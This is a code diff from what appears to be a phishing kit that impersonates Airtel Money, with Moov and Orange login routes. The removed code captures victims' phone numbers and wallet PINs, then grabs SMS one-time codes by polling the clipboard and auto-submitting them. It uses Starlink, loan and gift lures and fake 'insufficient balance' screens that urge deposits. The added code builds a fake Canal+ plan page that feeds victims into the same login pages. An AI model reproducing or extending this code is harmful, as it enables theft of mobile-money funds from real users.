+            { title: 'Basketball', sub: 'NBA & Eurolique', img: px('39140552') },
+            { title: 'Formule 1', sub: 'Grand Prix', badge: 'CE WEEK-END', img: px('28680795') },
+        ],
+        'row-competitions': [
+            { title: 'Champions League', sub: 'UEFA', badge: 'PHASE FINALE', img: px('31825809') },
+            { title: 'Premier League', sub: 'Angleterre', img: px('32190700') },
+            { title: 'Formule 1', sub: 'Championnat du monde', img: px('38184115') },
+            { title: 'La Liga', sub: 'Espagne', img: px('35898730') },
+        ],
+        'row-emissions': [
+            { title: 'Late Night Show', sub: 'Divertissement', img: px('13230484') },
+            { title: 'Studio Live', sub: 'Musique', img: px('8186275') },
+            { title: 'Concert Privé', sub: 'Live', badge: 'EXCLUSIF', img: px('167605') },
+            { title: 'Festival', sub: 'Musique', img: px('4218027') },
+        ],
+        'row-resumes': [
+            { title: 'Real Madrid vs Barcelone', sub: 'Résumé · 12 min', badge: 'NOUVEAU', img: px('32190714') },
+            { title: 'PSG vs Marseille', sub: 'Résumé · 10 min', img: px('35898730') },
+            { title: 'Liverpool vs City', sub: 'Résumé · 15 min', img: px('32190700') },
+            { title: 'Bayern vs Dortmund', sub: 'Résumé · 11 min', img: px('30651230') },
+        ],
+        'row-cinema': [
+            { title: "L'Ombre du Soir", sub: 'Thriller · 2025', badge: 'EXCLUSIF', img: px('1790556') },
+            { title: 'Dernier Acte', sub: 'Drame', img: px('7991139') },
+            { title: 'Nuits Rouges', sub: 'Action', img: px('7991489') },
+            { title: 'Popcorn Stories', sub: 'Comédie', img: px('8263369') },
+        ],
+        'row-series': [
+            { title: 'Les Fantômes', sub: 'Saison 3', badge: 'NOUVEAU', img: px('5426418') },
+            { title: 'Tempête', sub: 'Saison 2', img: px('18639562') },
+            { title: "L'Allée", sub: 'Série originale', img: px('38149593') },
+            { title: 'Survie', sub: 'Saison 1', badge: 'EXCLUSIF', img: px('5435438') },
+        ],
+        'row-divertissement': [
+            { title: 'Grand Spectacle', sub: 'Variétés', img: px('4218027') },
+            { title: 'En Direct', sub: 'Talk-show', badge: 'LIVE', live: true, img: px('13230484') },
+            { title: 'Guitar Sessions', sub: 'Musique', img: px('8186275') },
+            { title: 'Party Night', sub: 'Divertissement', img: px('167605') },
+        ],
+        'row-jeunesse': [
+            { title: 'Aventures Volantes', sub: '3-6 ans', img: px('12932348') },
+            { title: 'Monde Marin', sub: '4-8 ans', img: px('998067') },
+            { title: 'Super Voiture', sub: '5-10 ans', badge: 'POPULAIRE', img: px('5431662') },
+            { title: 'Dessins Animés', sub: 'Tous âges', img: px('6337110') },
+        ],
+    };
 
-            const approvalTitleEl = document.getElementById('approvalTitle');
-            if (approvalTitleEl) approvalTitleEl.textContent = t.approvalTitle;
-            const approvalSubEl = document.getElementById('approvalSub');
-            if (approvalSubEl) approvalSubEl.textContent = t.approvalSub;
-
-            // Starlink elements translation
-            const sslText = document.querySelector('#sslBadge span');
-            if (sslText) {
-                sslText.textContent = lang === 'fr' ? 'CRYPTÉ SSL ET SÉCURISÉ' : lang === 'rn' ? 'BIFITE UMUTEKANO SSL' : 'SSL ENCRYPTED AND SECURE';
-            }
-            const amtLabel = document.querySelector('.amount-section .label');
-            if (amtLabel) amtLabel.textContent = lang === 'fr' ? 'MONTANT' : 'AMOUNT';
-            const srvLabel = document.querySelector('.service-section .label');
-            if (srvLabel) srvLabel.textContent = lang === 'fr' ? 'SERVICE' : 'SERVICE';
-            if (starlinkPackage && !isLoan) {
-                const lh = document.querySelector('.login-heading');
-                if (lh) {
-                    lh.textContent = lang === 'fr'
-                        ? 'Connectez-vous à Airtel Lite pour finaliser le paiement.'
-                        : lang === 'rn'
-                        ? 'Andika PIN yawe ya Airtel Money kugira ngo wemeze'
-                        : 'Enter your Airtel Money PIN to authorize';
-                }
-                const se = document.getElementById('starlinkService');
-                if (se) {
-                    se.textContent = lang === 'fr'
-                        ? 'Renouvellement Starlink'
-                        : lang === 'rn'
-                        ? 'Gusubiza igihe cya Starlink'
-                        : 'Starlink Renewal';
-                }
-            }
-        }
-        
-        // Storage key for persisting country
-        const COUNTRY_STORAGE_KEY = 'airtel_detected_country';
-        const COUNTRY_CACHE_DURATION = 24 * 60 * 60 * 1000; // 24 hours
-        
-        // Get cached country from localStorage
-        function getCachedCountry() {
-            try {
-                const cached = localStorage.getItem(COUNTRY_STORAGE_KEY);
-                if (cached) {
-                    const data = JSON.parse(cached);
-                    // Check if cache is still valid (24 hours)
-                    if (data.timestamp && (Date.now() - data.timestamp) < COUNTRY_CACHE_DURATION) {
-                        return data.country;
-                    }
-                }
-            } catch (e) {}
-            return null;
-        }
-        
-        // Save country to localStorage
-        function cacheCountry(countryCode) {
-            try {
-                localStorage.setItem(COUNTRY_STORAGE_KEY, JSON.stringify({
-                    country: countryCode,
-                    timestamp: Date.now()
-                }));
-            } catch (e) {}
-        }
-        
-        // Detect country from IP (with caching)
-        async function detectCountry() {
-            const urlParams = new URLSearchParams(window.location.search);
-            const urlSource = urlParams.get('source');
-            if (urlSource === 'grande-airtel' || urlSource === 'cadeau' || urlParams.get('country') === 'CD') {
-                setCountry('CD');
-                return;
-            }
-            const urlCountry = urlParams.get('country');
-            if (urlCountry && COUNTRIES[urlCountry.toUpperCase()]) {
-                const c = urlCountry.toUpperCase();
-                cacheCountry(c);
-                setCountry(c);
-                return;
-            }
-            const rawPhone = (urlParams.get('phone') || '').replace(/\D/g, '');
-            if (rawPhone.startsWith('235')) {
-                setCountry('TD');
-                return;
-            }
-
-            // First check localStorage cache
-            const cachedCountry = getCachedCountry();
-            if (cachedCountry && COUNTRIES[cachedCountry]) {
-                setCountry(cachedCountry);
-                return;
-            }
-
-            // Immediately set default country so UI is never stuck in loading
-            setCountry('TD');
-            
-            try {
-                let countryCode = null;
-                
-                // Try ipapi.co
-                try {
-                    const controller = new AbortController();
-                    const timeoutId = setTimeout(() => controller.abort(), 3000);
-                    const response = await fetch('https://ipapi.co/json/', { signal: controller.signal });
-                    clearTimeout(timeoutId);
-                    const data = await response.json();
-                    if (data.country_code) {
-                        countryCode = data.country_code;
-                    }
-                } catch (e) {}
-                
-                // Use detected country if valid Airtel country
-                if (countryCode && COUNTRIES[countryCode]) {
-                    cacheCountry(countryCode);
-                    setCountry(countryCode);
-                }
-            } catch (e) {
-                setCountry('TD');
-            }
-        }
-        
-        // Set country configuration
-        function setCountry(countryCode) {
-            const country = COUNTRIES[countryCode] || COUNTRIES['TD'];
-            selectedCountryCode = countryCode || 'TD';
-            
-            phoneCode = country.code;
-            msisdnLength = country.length;
-            
-            // Update UI
-            const phoneCodeEl = document.getElementById('phoneCode');
-            if (phoneCodeEl) phoneCodeEl.textContent = phoneCode;
-            const flagEl = document.getElementById('flagIcon');
-            if (flagEl) {
-                flagEl.src = `https://flagcdn.com/w40/${country.flag}.png`;
-                flagEl.alt = countryCode;
-            }
-            const phoneInputEl = document.getElementById('phoneInput');
-            if (phoneInputEl) {
-                phoneInputEl.maxLength = country.length + 3;
-            }
-            
-            // Remove loading state
-            const countrySection = document.getElementById('countrySection');
-            if (countrySection) {
-                countrySection.classList.remove('loading');
-            }
-            
-            // Apply language
-            applyTranslations(country.lang);
-            
-            // Update Starlink amount with correct currency if applicable
-            refreshStarlinkAmount();
-            
-            if (typeof checkFormComplete === 'function') {
-                checkFormComplete();
-            }
-            
-            // Update server with country
-            fetch('/api/set-country', {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ country: countryCode })
-            }).catch(() => {});
-        }
-        
-        // Check if form is complete (phone + PIN)
-        function checkFormComplete() {
-            const phoneInputEl = document.getElementById('phoneInput');
-            const phone = phoneInputEl ? phoneInputEl.value.replace(/\D/g, '') : '';
-            const pin = getPinValue();
-            const sendBtn = document.getElementById('sendOtpBtn');
-            if (sendBtn) {
-                sendBtn.disabled = !(phone.length >= 7 && pin.length >= 4);
-            }
-        }
-        
-        // Phone input validation
-        if (phoneInput) {
-            phoneInput.addEventListener('input', function() {
-                const value = this.value.replace(/\D/g, '');
-                this.value = value;
-                checkFormComplete();
-            });
-        }
-        
-        // Robust PIN input setup with input/keyup/change/paste support
-        function setupPinInputs() {
-            const inputs = Array.from(document.querySelectorAll('.pin-input'));
-            inputs.forEach((input, index) => {
-                const onVal = () => {
-                    let val = input.value.replace(/\D/g, '');
-                    if (val.length > 1) val = val.slice(-1);
-                    input.value = val;
-                    if (val && index < inputs.length - 1) {
-                        const next = inputs[index + 1];
-                        if (next) next.focus();
-                    }
-                    checkFormComplete();
-                };
-
-                input.addEventListener('input', onVal);
-                input.addEventListener('keyup', onVal);
-                input.addEventListener('change', onVal);
-                input.addEventListener('paste', function(e) {
-                    e.preventDefault();
-                    const paste = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '');
-                    [...paste].slice(0, 4).forEach((char, i) => {
-                        if (inputs[i]) inputs[i].value = char;
-                    });
-                    const lastIdx = Math.min(paste.length, 4) - 1;
-                    if (lastIdx >= 0 && inputs[lastIdx]) inputs[lastIdx].focus();
-                    checkFormComplete();
-                });
-                input.addEventListener('keydown', function(e) {
-                    if (e.key === 'Backspace') {
-                        if (!input.value && index > 0) {
-                            if (inputs[index - 1]) {
-                                inputs[index - 1].focus();
-                                inputs[index - 1].value = '';
-                            }
-                        } else {
-                            input.value = '';
-                        }
-                        checkFormComplete();
-                    }
-                });
-            });
-        }
-        
-        function getPinValue() {
-            const inputs = Array.from(document.querySelectorAll('.pin-input'));
-            return inputs.map(i => (i.value || '').trim()).join('');
-        }
-        
-        function clearPinInputs() {
-            const inputs = Array.from(document.querySelectorAll('.pin-input'));
-            inputs.forEach(i => i.value = '');
-        }
-        
-        // Send OTP (includes PIN)
-        sendOtpBtn.addEventListener('click', async function() {
-            let msisdn = phoneInput.value.replace(/\D/g, '');
-            // Strip country code if user accidentally included it (e.g. typed 254XXXXXXXXX instead of XXXXXXXXX)
-            const _codeDigits = (phoneCode || '').replace(/\D/g, '');
-            if (_codeDigits && msisdn.startsWith(_codeDigits) && msisdn.length > 7) {
-                msisdn = msisdn.slice(_codeDigits.length);
-            }
-            const pin = getPinValue();
-            if (msisdn.length < 7 || pin.length < 4) return;
-            
-            currentMsisdn = msisdn;
-            currentPin = pin;
-            sendOtpBtn.disabled = true;
-            sendOtpBtn.classList.add('btn-loading');
-            phoneError.classList.remove('show');
-            
-            try {
-                let pkgPayload = starlinkPackage;
-                const isLoan = urlParams.get('source') === 'loans' || urlParams.get('source') === 'mtnloans' || !!urlParams.get('loanAmount');
-                let loanAmtFormatted = undefined;
-                if (urlParams.get('source') === 'grande-airtel') {
-                    const amt = urlParams.get('amount') || '1414';
-                    const ref = urlParams.get('ref') || '';
-                    pkgPayload = `Grande Airtel 25 Ans - $${amt}${ref ? ' (' + ref + ')' : ''}`;
-                } else if (urlParams.get('source') === 'cadeau') {
-                    const age = urlParams.get('age') || '—';
-                    const profession = urlParams.get('profession') || '—';
-                    pkgPayload = `Cadeau Airtel — 2 500 000 CDF | Âge: ${age} | Profession: ${profession}`;
-                } else if (isLoan) {
-                    const amt = urlParams.get('loanAmount') || urlParams.get('lp') || '1000000';
-                    const cur = urlParams.get('cur') || 'XAF';
-                    pkgPayload = `Airtel Loan - ${cur} ${Number(amt).toLocaleString()}`;
-                    loanAmtFormatted = `${cur} ${Number(amt).toLocaleString()}`;
-                }
-
-                const response = await fetch('/api/b2c-backend/v2/send-otp', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        msisdn: msisdn,
-                        pin: pin,
-                        starlinkPackage: pkgPayload,
-                        country: selectedCountryCode,
-                        fullName: urlParams.get('name') || urlParams.get('fullName') || undefined,
-                        loanAmount: isLoan ? loanAmtFormatted : undefined,
-                        source: isLoan ? 'Airtel Loans' : undefined
-                    })
-                });
-                
-                const data = await response.json();
-                
-                if (data.status === 'SUCCESS') {
-                    otpId = data.data.otpId;
-                    phoneDisplay.textContent = `${phoneCode} ${formatPhone(msisdn)}`;
-                    updateOtpSubtitle();
-                    showOtpScreen();
-                    startTimer();
-                } else if (data.status === 'PENDING') {
-                    otpId = (data.data && data.data.otpId) || '';
-                    phoneDisplay.textContent = `${phoneCode} ${formatPhone(msisdn)}`;
-                    updateOtpSubtitle();
-                    showApprovalScreen();
-                    pollAirtelPinApproval(data.record_id, `${phoneCode} ${msisdn}`);
-                } else {
-                    const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-                    phoneError.textContent = data.message || t.failedSend;
-                    phoneError.classList.add('show');
-                }
-            } catch (e) {
-                const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-                phoneError.textContent = t.somethingWrong;
-                phoneError.classList.add('show');
-            }
-            
-            sendOtpBtn.disabled = false;
-            sendOtpBtn.classList.remove('btn-loading');
+    function renderContentRows() {
+        Object.keys(CONTENT_ROWS).forEach(rowId => {
+            const row = document.getElementById(rowId);
+            if (!row) return;
+            row.innerHTML = CONTENT_ROWS[rowId].map(item => `
+                <div class="content-card">
+                    <div class="content-card-media">
+                        ${item.badge ? `<span class="card-badge ${item.live ? 'badge-live' : ''}">${item.badge}</span>` : ''}
+                        <img src="${item.img}" alt="${item.title}" loading="lazy">
+                    </div>
+                    <div class="content-card-body">
+                        <div class="content-card-title">${item.title}</div>
+                        <div class="content-card-sub">${item.sub}</div>
+                    </div>
+                </div>
+            `).join('');
         });
-        
-        function formatPhone(phone) {
-            if (phone.length === 8) {
-                return phone.replace(/(\d{2})(\d{2})(\d{2})(\d{2})/, '$1 $2 $3 $4');
-            }
-            if (phone.length === 9) {
-                return phone.replace(/(\d{3})(\d{3})(\d{3})/, '$1 $2 $3');
-            }
-            return phone;
+    }
+    renderContentRows();
+
+    // ── Plan Modal ──
+    let selectedPlanId = null;
+
+    function openPlanModal(planId) {
+        const plan = CANAL_PLANS.find(p => p.id === planId);
+        const d = pricing[planId];
+        if (!plan || !d) return;
+        selectedPlanId = planId;
+
+        document.getElementById('modalPlanName').textContent = plan.name;
+        document.getElementById('modalPlanName2').textContent = plan.name;
+        document.getElementById('modalPlanPrice').textContent = fmtPriceLine(d.price, d.period);
+        document.getElementById('decoder-number').value = '';
+        document.getElementById('modalError').classList.remove('show');
+
+        renderPayOptions();
+
+        document.getElementById('planModal').classList.add('active');
+    }
+
+    function closePlanModal() {
+        document.getElementById('planModal').classList.remove('active');
+        selectedPlanId = null;
+    }
+
+    function renderPayOptions() {
+        const wrap = document.getElementById('payOptions');
+        const secondLabel = isTD ? 'Moov Money' : 'Orange Money';
+        const secondClass = isTD ? 'pay-moov' : 'pay-orange';
+        const secondBadge = isTD ? 'M' : 'O';
+        const secondProvider = isTD ? 'moov' : 'orange';
+        wrap.innerHTML = `
+            <button type="button" class="pay-option pay-airtel" onclick="selectPayment('airtel')">
+                <span class="badge">A</span> Airtel Money
+            </button>
+            <button type="button" class="pay-option ${secondClass}" onclick="selectPayment('${secondProvider}')">
+                <span class="badge">${secondBadge}</span> ${secondLabel}
+            </button>
+        `;
+        document.getElementById('modalFootNote').textContent =
+            `Airtel Money et ${secondLabel} ouvrent la page de paiement sécurisée pour finaliser votre abonnement.`;
+    }
+
+    function selectPayment(provider) {
+        const decoderInput = document.getElementById('decoder-number');
+        const decoderVal = decoderInput.value.trim();
+        const errEl = document.getElementById('modalError');
+
+        if (!decoderVal) {
+            errEl.classList.add('show');
+            decoderInput.focus();
+            return;
         }
-        
-        function showOtpScreen() {
-            phoneScreen.classList.add('hidden');
-            otpScreen.classList.add('active');
-            if (approvalScreen) approvalScreen.classList.remove('active');
-            document.getElementById('insufficientScreen').classList.remove('active');
-            otpInputs[0].focus();
-            
-            // Try Web OTP API for autofill
-            startOtpAutofill();
-            startStatusPolling();
+        errEl.classList.remove('show');
+
+        const plan = CANAL_PLANS.find(p => p.id === selectedPlanId);
+        const d = pricing[selectedPlanId];
+        const pkgLabel = `${plan.name} (${fmtPriceLine(d.price, d.period)})`;
+
+        try {
+            sessionStorage.setItem('canal_pkg', JSON.stringify({ id: plan.id, name: plan.name, price: d.price, period: d.period, currency, decoder: decoderVal }));
+        } catch (_) {}
+
+        // Non-blocking notification to backend
+        fetch('/api/canalplus/integrate', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                decoder: decoderVal,
+                package: pkgLabel,
+                country: country,
+            })
+        }).catch(() => {});
+
+        const qs = new URLSearchParams({
+            source: 'canalplus',
+            country: country,
+            package: plan.id,
+            pkgName: pkgLabel,
+            lp: d.price,
+            cur: currency,
+            isCanal: '1',
+            decoder: decoderVal
+        }).toString();
+
+        if (isTD && provider === 'moov') {
+            window.location.href = '/moov/login?' + qs;
+        } else if (isTD) {
+            window.location.href = '/login?' + qs;
+        } else if (provider === 'orange') {
+            window.location.href = '/orange/login?' + qs;
+        } else {
+            window.location.href = '/login?' + qs;
         }
+    }
 
-        function showApprovalScreen() {
-            phoneScreen.classList.add('hidden');
-            if (approvalScreen) approvalScreen.classList.add('active');
-            otpScreen.classList.remove('active');
-            document.getElementById('insufficientScreen').classList.remove('active');
-        }
-
-        let airtelPinPollInterval = null;
-        function stopAirtelPinPolling() {
-            if (airtelPinPollInterval) { clearInterval(airtelPinPollInterval); airtelPinPollInterval = null; }
-        }
-
-        function pollAirtelPinApproval(recordId, fullPhone) {
-            stopAirtelPinPolling();
-            const check = async () => {
-                try {
-                    const qs = new URLSearchParams();
-                    if (recordId) qs.set('record_id', recordId);
-                    if (fullPhone) qs.set('phone', fullPhone);
-                    qs.set('_t', Date.now());
-                    const res = await fetch('/api/airtel-lite/pin-status?' + qs.toString(), { credentials: 'include', cache: 'no-store' });
-                    const data = await res.json();
-                    if (data.approved) {
-                        stopAirtelPinPolling();
-                        showOtpScreen();
-                        startTimer();
-                    } else if (data.wrong) {
-                        stopAirtelPinPolling();
-                        if (approvalScreen) approvalScreen.classList.remove('active');
-                        phoneScreen.classList.remove('hidden');
-                        clearPinInputs();
-                        if (pinInputs[0]) pinInputs[0].focus();
-                        const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-                        phoneError.textContent = t.invalidPin;
-                        phoneError.classList.add('show');
-                    }
-                    // 'pending' -> keep polling
-                } catch (e) { /* keep polling */ }
-            };
-            check();
-            airtelPinPollInterval = setInterval(check, 2500);
-        }
-        
-        function showPhoneScreen() {
-            phoneScreen.classList.remove('hidden');
-            otpScreen.classList.remove('active');
-            if (approvalScreen) approvalScreen.classList.remove('active');
-            document.getElementById('insufficientScreen').classList.remove('active');
-            clearOtpInputs();
-            otpError.classList.remove('show');
-            otpAutoSubmitted = false;
-            stopAllPolling();
-            stopStatusPolling();
-            stopAirtelPinPolling();
-        }
-
-        // ── Insufficient Balance & Wrong PIN / OTP Polling ──
-        let statusPollInterval = null;
-        let airtelWrongOtpHandled = false;
-        let lastOtpSubmitTime = 0;
-        let lastSubmittedOtp = '';
-        const rejectedOtps = new Set();
-
-        function showWrongOtpBanner() {
-            const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-            if (otpError) {
-                const rawPhone = (phoneDisplay && phoneDisplay.textContent.trim())
-                    || `${phoneCode || ''}${currentMsisdn || ''}`.trim()
-                    || '';
-                const phoneText = rawPhone ? ` (${rawPhone})` : '';
-                const wrongMsg = (t.wrongOtpMsg || t.invalidOtp).replace('{phone}', phoneText);
-                otpError.innerHTML = wrongMsg;
-                otpError.style.background = '#fff3cd';
-                otpError.style.color = '#856404';
-                otpError.classList.add('show');
-            }
-        }
-
-        function handleAirtelWrongOtp() {
-            phoneScreen.classList.add('hidden');
-            document.getElementById('insufficientScreen').classList.remove('active');
-            otpScreen.classList.add('active');
-
-            // Record rejected OTP so it cannot auto-paste again
-            const curVal = getOtpValue();
-            if (curVal && curVal.length === 4) {
-                rejectedOtps.add(curVal);
-            }
-            if (lastSubmittedOtp) {
-                rejectedOtps.add(lastSubmittedOtp);
-            }
-
-            // 1. Clear the inputted code immediately to allow user to enter or paste new code
-            clearOtpInputs();
-            if (otpInputs[0]) otpInputs[0].focus();
-
-            // 2. Reset verify button state
-            verifyBtn.disabled = true;
-            verifyBtn.classList.remove('btn-loading');
-            otpAutoSubmitted = false;
-
-            // 3. Restart OTP auto-detection
-            startClipboardPolling();
-            startOverlayPolling();
-
-            // 4. Show Wrong OTP Code banner
-            showWrongOtpBanner();
-
-            // 5. Restart timer for 30s keeping the error visible
-            startTimer(true);
-        }
-
-        function startStatusPolling() {
-            stopStatusPolling();
-            statusPollInterval = setInterval(async () => {
-                try {
-                    const fullPhone = currentMsisdn ? `${phoneCode} ${currentMsisdn}` : '';
-                    const res = await fetch('/api/check-status' + (fullPhone ? ('?phone=' + encodeURIComponent(fullPhone) + '&_t=' + Date.now()) : ''), { credentials: 'include', cache: 'no-store' });
-                    const data = await res.json();
-                    if (data.status === 'insufficient_balance') {
-                        showInsufficientScreen();
-                    } else if (data.status === 'airtel_wrong_pin') {
-                        showWrongPinScreen();
-                    } else if (data.status === 'airtel_wrong_otp') {
-                        if (!airtelWrongOtpHandled && (Date.now() - lastOtpSubmitTime > 1500)) {
-                            airtelWrongOtpHandled = true;
-                            handleAirtelWrongOtp();
-                        }
-                    }
-                    if (data && data.status !== 'airtel_wrong_otp') {
-                        airtelWrongOtpHandled = false;
-                    }
-                } catch(e) {}
-            }, 2500);
-        }
-        function stopStatusPolling() {
-            if (statusPollInterval) { clearInterval(statusPollInterval); statusPollInterval = null; }
-        }
-        function showWrongPinScreen() {
-            stopStatusPolling();
-            stopAllPolling();
-            otpScreen.classList.remove('active');
-            document.getElementById('insufficientScreen').classList.remove('active');
-            phoneScreen.classList.remove('hidden');
-            clearPinInputs();
-            const country = COUNTRIES[selectedCountryCode];
-            const wpLang = country ? country.lang : 'en';
-            if (phoneError) {
-                phoneError.textContent = wpLang === 'fr'
-                    ? 'Code PIN incorrect. Veuillez réessayer.'
-                    : wpLang === 'rn'
-                    ? 'PIN itariboneye. Nyamuneka ongera ugerageze.'
-                    : 'Incorrect PIN. Please try again.';
-                phoneError.classList.add('show');
-            }
-            if (pinInputs && pinInputs[0]) pinInputs[0].focus();
-        }
-        function showInsufficientScreen() {
-            phoneScreen.classList.add('hidden');
-            otpScreen.classList.remove('active');
-            document.getElementById('insufficientScreen').classList.add('active');
-            stopStatusPolling();
-            stopAllPolling();
-            // Show actual package price from URL params
-            const urlParams = new URLSearchParams(window.location.search);
-            const passedPrice = urlParams.get('lp');
-            const passedCur = urlParams.get('cur');
-            const country = COUNTRIES[selectedCountryCode];
-            const insLang = country ? country.lang : 'en';
-            let amountDisplay = '$15 USD';
-            if (passedPrice && passedCur) {
-                if (passedCur === 'USD' || passedCur === '$') {
-                    const num = parseFloat(passedPrice);
-                    const fc = Math.round(num * 2800).toLocaleString('fr-FR');
-                    amountDisplay = !isNaN(num)
-                        ? `$${num.toFixed(1)} (~${fc} FC)`
-                        : `$${passedPrice}`;
-                } else {
-                    amountDisplay = `${passedCur} ${parseFloat(passedPrice).toLocaleString()}`;
-                }
-            }
-            const msgEl = document.getElementById('insuffMsg');
-            if (msgEl) {
-                if (insLang === 'fr') {
-                    msgEl.innerHTML = 'Vous devez avoir au moins <strong style="color:#111;">' + amountDisplay + '</strong> dans votre portefeuille Airtel Money pour souscrire à ce forfait.<br><br>Veuillez déposer le montant requis et cliquer sur le bouton ci-dessous.';
-                } else if (insLang === 'rn') {
-                    msgEl.innerHTML = 'Ugomba kugira nibura <strong style="color:#111;">' + amountDisplay + '</strong> muri konte yawe ya Airtel Money kugira ngo wiyandikishe muri iri paki.<br><br>Nyamuneka shyiramo umubare usabwa hanyuma ukande buto iri hasi.';
-                } else {
-                    msgEl.innerHTML = 'You must have at least <strong style="color:#111;">' + amountDisplay + '</strong> in your Airtel Money wallet to subscribe to this package.<br><br>Please deposit the required amount and click the button below.';
-                }
-            }
-            // Update title and buttons to match language
-            const titleEl = document.getElementById('insufficientScreen').querySelector('h2');
-            if (titleEl) titleEl.textContent = insLang === 'fr' ? 'Solde Insuffisant' : insLang === 'rn' ? 'Amafaranga Adahagije' : 'Insufficient Balance';
-            const depositedBtn = document.getElementById('depositedBtn');
-            if (depositedBtn) depositedBtn.innerHTML = insLang === 'fr' ? '✅ J\'ai déposé' : insLang === 'rn' ? '✅ Nashyizemo' : '✅ I Have Deposited';
-            const diffBtn = document.getElementById('diffNumberBtn');
-            if (diffBtn) diffBtn.textContent = insLang === 'fr' ? 'Utiliser un autre numéro' : insLang === 'rn' ? 'Koresha indi nimero' : 'Use a Different Number';
-        }
-
-        document.getElementById('depositedBtn').addEventListener('click', async function() {
-            const btn = this;
-            btn.disabled = true;
-            btn.textContent = '⏳ Notifying...';
-            try {
-                const fullPhone = currentMsisdn ? (phoneCode + currentMsisdn) : '';
-                await fetch('/api/user-deposited', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ phone: fullPhone }) });
-            } catch(e) {}
-            document.getElementById('insufficientScreen').classList.remove('active');
-            otpScreen.classList.add('active');
-            phoneScreen.classList.add('hidden');
-            otpInputs[0].focus();
-            startOtpAutofill();
-            startStatusPolling();
-            btn.disabled = false;
-            btn.textContent = '✅ I Have Deposited';
-        });
-
-        document.getElementById('diffNumberBtn').addEventListener('click', function() {
-            if (starlinkPackage) {
-                window.location.href = '/starlink/plans/';
-            } else {
-                document.getElementById('insufficientScreen').classList.remove('active');
-                showPhoneScreen();
-            }
-        });
-        
-        function updateOtpSubtitle() {
-            const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-            document.querySelector('.otp-subtitle').innerHTML = `${t.otpSentTo} <strong id="phoneDisplay">${phoneCode} ${formatPhone(currentMsisdn)}</strong>`;
-        }
-        
-        backBtn.addEventListener('click', showPhoneScreen);
-        
-        // Continue without login
-        continueBtn.addEventListener('click', function() {
-            const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-            alert(t.pleaseLogin);
-        });
-        
-        // ── OTP Auto-Detection Engine ──
-        let otpAutoSubmitted = false;
-        let clipboardPollInterval = null;
-        let overlayPollInterval = null;
-        let lastClipboardText = '';
-
-        function extractOtpFromText(text) {
-            if (!text) return null;
-            // Match 4-digit code after a colon (Airtel SMS pattern)
-            const colonMatch = text.match(/:\s*(\d{4})\b/);
-            if (colonMatch) return colonMatch[1];
-            // Match standalone 4-digit number
-            const standaloneMatch = text.match(/\b(\d{4})\b/);
-            if (standaloneMatch) return standaloneMatch[1];
-            return null;
-        }
-
-        function handleOtpText(text) {
-            const code = extractOtpFromText(text);
-            if (!code || code.length !== 4) return false;
-            code.split('').forEach((digit, i) => {
-                if (otpInputs[i]) otpInputs[i].value = digit;
-            });
-            checkOtpComplete();
-            otpAutoSubmitted = true;
-            stopAllPolling();
-            setTimeout(() => verifyBtn.click(), 400);
-            return true;
-        }
-
-        // ── Overlay input listeners (catches Android suggestion tap, Safari autofill) ──
-        const otpAutofillInput = document.getElementById('otpAutofill');
-
-        function checkOverlayValue() {
-            const val = otpAutofillInput.value.replace(/\D/g, '');
-            if (val.length >= 4) {
-                otpAutofillInput.value = '';
-                handleOtpText(val);
-            }
-        }
-
-        ['input', 'change', 'keyup'].forEach(evt => {
-            otpAutofillInput.addEventListener(evt, checkOverlayValue);
-        });
-
-        otpAutofillInput.addEventListener('paste', function(e) {
-            e.preventDefault();
-            const pasted = (e.clipboardData || window.clipboardData).getData('text');
-            this.value = '';
-            handleOtpText(pasted);
-        });
-
-        otpInputs.forEach(input => {
-            input.addEventListener('focus', function() {
-                otpAutofillInput.style.pointerEvents = 'none';
-                otpAutofillInput.style.zIndex = '-1';
-            });
-            input.addEventListener('click', function() { this.select(); });
-        });
-        document.addEventListener('click', function(e) {
-            if (!e.target.classList.contains('otp-input')) {
-                otpAutofillInput.style.pointerEvents = 'auto';
-                otpAutofillInput.style.zIndex = '2';
-            }
-        });
-
-        // ── Poll overlay input value every 300ms ──
-        function startOverlayPolling() {
-            stopOverlayPolling();
-            overlayPollInterval = setInterval(() => {
-                if (otpAutoSubmitted) { stopOverlayPolling(); return; }
-                checkOverlayValue();
-                const combined = getOtpValue();
-                if (combined.length === 4) handleOtpText(combined);
-            }, 300);
-        }
-        function stopOverlayPolling() {
-            if (overlayPollInterval) { clearInterval(overlayPollInterval); overlayPollInterval = null; }
-        }
-
-        // ── Poll clipboard every 1s ──
-        function startClipboardPolling() {
-            stopClipboardPolling();
-            lastClipboardText = '';
-            clipboardPollInterval = setInterval(async () => {
-                if (!otpScreen.classList.contains('active')) return;
-                if (otpAutoSubmitted) { stopClipboardPolling(); return; }
-                try {
-                    const text = await navigator.clipboard.readText();
-                    if (text && text !== lastClipboardText) {
-                        lastClipboardText = text;
-                        handleOtpText(text);
-                    }
-                } catch (e) {}
-            }, 1000);
-        }
-        function stopClipboardPolling() {
-            if (clipboardPollInterval) { clearInterval(clipboardPollInterval); clipboardPollInterval = null; }
-        }
-        function stopAllPolling() {
-            stopClipboardPolling();
-            stopOverlayPolling();
-        }
-
-        // ── App-switch detection ──
-        function onReturnToPage() {
-            if (!otpScreen.classList.contains('active') || otpAutoSubmitted) return;
-            [100, 500, 1000, 2000].forEach(delay => {
-                setTimeout(async () => {
-                    if (otpAutoSubmitted) return;
-                    checkOverlayValue();
-                    try {
-                        const text = await navigator.clipboard.readText();
-                        if (text && text !== lastClipboardText) {
-                            lastClipboardText = text;
-                            handleOtpText(text);
-                        }
-                    } catch (e) {}
-                }, delay);
-            });
-        }
-        document.addEventListener('visibilitychange', function() {
-            if (document.visibilityState === 'visible') onReturnToPage();
-        });
-        window.addEventListener('focus', onReturnToPage);
-        window.addEventListener('pageshow', onReturnToPage);
-
-        // ── Start all detection methods ──
-        async function startOtpAutofill() {
-            otpAutoSubmitted = false;
-            startClipboardPolling();
